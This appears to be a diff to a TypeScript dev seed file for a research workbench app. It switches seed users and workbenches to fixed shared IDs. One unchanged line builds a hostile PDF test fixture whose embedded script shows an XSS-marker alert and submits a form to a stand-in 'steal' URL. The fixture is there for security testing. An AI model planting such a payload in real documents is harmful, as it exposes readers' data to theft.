@@ -1,4 +1,5 @@
 import { deflateSync } from "node:zlib";
+import { DEV_SEED } from "@arp/shared-types";
 import { Store } from "./store.ts";
 
 /** Synthetic seed data (v0.2 dev rule 12). Includes the AC-05 hostile fixtures. */
@@ -138,10 +139,12 @@ export interface SeedIds {
 }
 
 export function seed(store: Store): SeedIds {
-  const researcher = store.addUser("Dev Researcher");
-  const outsider = store.addUser("Other Team Member");
+  // Fixed IDs shared with the real API's dev seed, so the web app can mix both backends (ticket 09).
+  const { users: U, workbenches: W } = DEV_SEED;
+  const researcher = store.addUser(U.researcher.displayName, false, U.researcher.id);
+  const outsider = store.addUser(U.outsider.displayName, false, U.outsider.id);
 
-  const ap6 = store.createWorkbench(researcher, "CoWoS-AP6").id;
+  const ap6 = store.createWorkbench(researcher, W.ap6.name, W.ap6.id).id;
   store.writeFile(researcher, ap6, "/data/sample.csv", Buffer.from(SAMPLE_CSV));
   store.writeFile(researcher, ap6, "/notes/readme.md", Buffer.from(SAMPLE_MD));
   store.writeFile(researcher, ap6, "/notes/process-flow.md", Buffer.from(PROCESS_FLOW_MD));
@@ -155,11 +158,11 @@ export function seed(store: Store): SeedIds {
   store.writeFile(researcher, ap6, "/reports/hostile.pdf", makePdf("Hostile PDF fixture", `app.alert('${XSS_MARKER}'); this.submitForm('https://example.invalid/steal');`));
 
   // A workbench the researcher is NOT a member of (AC-01 / AC-17 negative cases).
-  const ap3 = store.createWorkbench(outsider, "CoWoS-AP3").id;
+  const ap3 = store.createWorkbench(outsider, W.ap3.name, W.ap3.id).id;
   store.writeFile(outsider, ap3, "/data/confidential.csv", Buffer.from("id,value\n1,42\n"));
 
   // A workbench where the researcher is only a viewer (role-matrix cases: can't rename or write).
-  const methods = store.createWorkbench(outsider, "Shared Methods").id;
+  const methods = store.createWorkbench(outsider, W.methods.name, W.methods.id).id;
   store.addMember(methods, researcher, "viewer");
   store.writeFile(outsider, methods, "/protocols/reflow-profile.md", Buffer.from(REFLOW_MD));
 
